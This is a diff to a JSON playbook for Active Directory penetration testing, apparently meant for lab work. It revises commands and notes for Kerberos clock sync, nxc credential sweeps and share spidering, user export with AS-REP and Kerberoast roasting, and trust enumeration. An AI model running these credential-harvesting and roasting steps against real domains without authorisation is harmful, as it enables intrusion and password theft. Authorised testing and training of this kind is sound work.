@@ -15132,8 +15132,9 @@
     "explanation": "Adds the DC under its FQDN, the bare domain and its short name"
    },
    {
-    "cmd": "sudo rdate -n $DC_IP || sudo ntpdate -u $DC_IP",
-    "explanation": "Aligns your clock to the DC's — rdate ships with Kali, ntpdate may need installing"
+    "cmd": "sudo timedatectl set-ntp off && sudo net time set -S $DC_IP && date",
+    "explanation": "Aligns your clock to the DC via samba, which is what is actually installed",
+    "note": "rdate and ntpdate are not installed on current Kali and have no apt candidate. samba's net is present and does the same job. Turning systemd time sync off first stops it immediately pulling your clock back to real time and re-breaking Kerberos."
    }
   ],
   "expected": "The /etc/hosts line echoed back, and a time value returned by the sync command. `nslookup $DC_HOST.domain.local` or a plain `ping $DC_HOST` should then resolve.",
@@ -15305,7 +15306,8 @@
    },
    {
     "cmd": "nxc_plus -t $IP -u user -p 'password' -d domain.local",
-    "explanation": "Your wrapper: sweeps SMB, LDAP, WinRM, MSSQL, RDP and SSH with the one credential"
+    "explanation": "Your wrapper: sweeps SMB, LDAP, WinRM, MSSQL, RDP and SSH with the one credential",
+    "note": "Sweeping every protocol against one host can take several minutes on a slow lab box — measured over 150s against a Windows member server. That is the tool working, not a hang."
    }
   ],
   "expected": "A [+] per host you can authenticate to, with \"(Pwn3d!)\" appended where the account is a local admin. Protocols that refuse the credential simply return [-].",
@@ -15363,7 +15365,8 @@
    },
    {
     "cmd": "nxc smb $IP -u user -p 'password' -d domain.local -M spider_plus",
-    "explanation": "Walks every readable share and indexes the filenames to /tmp — read the JSON, then fetch what looks useful"
+    "explanation": "Walks every readable share and indexes the filenames to /tmp — read the JSON, then fetch what looks useful",
+    "note": "Walking every readable share takes minutes on a host with real content — measured over 150s. Let it finish; the JSON index is written at the end."
    }
   ],
   "expected": "A share table: ADMIN$, C$, IPC$ and NETLOGON/SYSVOL are default. Anything else — Dev, Backups, Finance, Software — is what you came for. READ or WRITE appears beside the shares you can use.",
@@ -15576,12 +15579,16 @@
     "explanation": "Lists USER accounts with a registered SPN — these are the Kerberoastable ones"
    },
    {
+    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local --users-export users.txt",
+    "explanation": "Writes the domain user list to users.txt — the AS-REP command below needs it, and nothing earlier in the workflow created it"
+   },
+   {
     "cmd": "impacket-GetNPUsers domain.local/ -usersfile users.txt -dc-ip $DC_IP -no-pass",
-    "explanation": "AS-REP roasting: accounts with pre-auth disabled hand out a crackable hash with no credential at all"
+    "explanation": "AS-REP roasting against that user list: accounts with pre-auth disabled hand out a crackable hash with no credential at all"
    }
   ],
-  "expected": "GetUserSPNs prints a table of ServicePrincipalName, Name, MemberOf and PasswordLastSet, or nothing but the header. GetNPUsers either prints $krb5asrep$ hashes or reports that each user has pre-authentication enabled.",
-  "interpretation": "GetUserSPNs enumerates SPNs registered on USER accounts only, and that is the point: user-account passwords are human-chosen and crackable. Computer accounts also hold SPNs, but their passwords are 120-character machine-generated values, so roasting them is not worthwhile — do not confuse the two. A registered SPN proves only that the SPN is registered in AD; it does not prove the service is currently running or reachable, so confirm with a port scan before treating it as a live target. An empty result here is a genuine, complete finding: this domain has no conventional service accounts to roast. Mark it \"Complete — no findings\" and move on, rather than re-running the command with different tools.",
+  "expected": "GetUserSPNs prints a table of ServicePrincipalName, Name, MemberOf and PasswordLastSet, or \"No entries found!\". The export reports how many users it wrote. GetNPUsers then prints either $krb5asrep$ hashes, or one line per account explaining why not — \"doesn't have UF_DONT_REQUIRE_PREAUTH set\" for normal accounts and KDC_ERR_CLIENT_REVOKED for disabled ones such as Guest and krbtgt.",
+  "interpretation": "GetUserSPNs enumerates SPNs registered on USER accounts only, and that is the point: user-account passwords are human-chosen and crackable. Computer accounts also hold SPNs, but their passwords are 120-character machine-generated values, so roasting them is not worthwhile — do not confuse the two. A registered SPN proves only that the SPN is registered in AD; it does not prove the service is currently running or reachable, so confirm with a port scan before treating it as a live target. KDC_ERR_CLIENT_REVOKED is not a failure on your part — it means that account is disabled, which is normal for Guest, DefaultAccount and krbtgt. An empty result here is a genuine, complete finding: this domain has no conventional service accounts to roast. Mark it \"Complete — no findings\" and move on, rather than re-running the command with different tools.",
   "decision": [
    {
     "set": "done_find",
@@ -15809,11 +15816,11 @@
   ],
   "commands": [
    {
-    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local -M enum_trusts",
-    "explanation": "Enumerates trust relationships from the DC"
+    "cmd": "ldapsearch -x -H ldap://$DC_IP -D 'user@domain.local' -w 'password' -b 'CN=System,DC=domain,DC=local' '(objectClass=trustedDomain)'",
+    "explanation": "Reads the trustedDomain objects directly — the reliable way now that the nxc module is gone"
    }
   ],
-  "expected": "A list of trusted domains with direction and transitivity, or no output at all if the domain trusts nothing.",
+  "expected": "ldapsearch prints \"result: 0 Success\" and one dn per trusted domain, or Success with no dn entries at all when the domain trusts nothing.",
   "interpretation": "No trusts is the normal and expected answer in a single-domain lab — that is a complete check with no findings, not a failure. An inbound or bidirectional trust to a domain in your assigned scope is a genuine pivot opportunity; a trust to something outside your scope is out of bounds and must not be touched.",
   "decision": [
    {
@@ -15830,6 +15837,15 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local -M enum_trusts",
+    "explanation": "The old nxc trusts module",
+    "note": "REMOVED in current NetExec: it answers \"[REMOVED] This module moved to the --dc-list LDAP flag\" and enumerates nothing. That message is misleading too — --dc-list lists domain controllers, not trusts. Use the ldapsearch form above."
+   },
+   {
+    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local --dc-list",
+    "explanation": "Lists the domain controllers with their addresses — useful, but it is not a trust check"
+   },
    {
     "cmd": "ldapsearch -x -H ldap://$DC_IP -D 'user@domain.local' -w 'password' -b 'CN=System,DC=domain,DC=local' '(objectClass=trustedDomain)'",
     "explanation": "Reads the trustedDomain objects directly"
